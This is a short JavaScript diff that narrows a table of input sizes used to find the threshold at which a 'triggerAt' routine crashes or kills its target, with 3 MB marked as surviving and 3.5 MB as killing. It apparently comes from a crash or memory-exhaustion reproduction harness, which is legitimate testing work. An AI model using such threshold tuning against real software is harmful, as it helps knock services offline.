@@ -362,13 +362,11 @@
     // NEST stays fixed at CFG.NEST; only STR_LEN varies, so we measure one
     // variable. Output size = NEST*(NEST+1)*STR_LEN.
     var SIZE_LADDER = [
-      0x100000, // 1 MB   -> ~72 MB output
-      0x180000, // 1.5 MB -> ~108 MB
-      0x200000, // 2 MB   -> ~144 MB (known survivor)
-      0x280000, // 2.5 MB -> ~180 MB
-      0x300000, // 3 MB   -> ~216 MB
-      0x380000, // 3.5 MB -> ~252 MB
-      0x400000  // 4 MB   -> ~288 MB (known killer)
+      0x300000, // 3.0 MB   -> ~216 MB (known survivor)
+      0x320000, // 3.125 MB -> ~225 MB
+      0x340000, // 3.25 MB  -> ~234 MB
+      0x360000, // 3.375 MB -> ~243 MB
+      0x380000  // 3.5 MB   -> ~252 MB (known killer)
     ];
 
     function triggerAt(strLen, nest) {
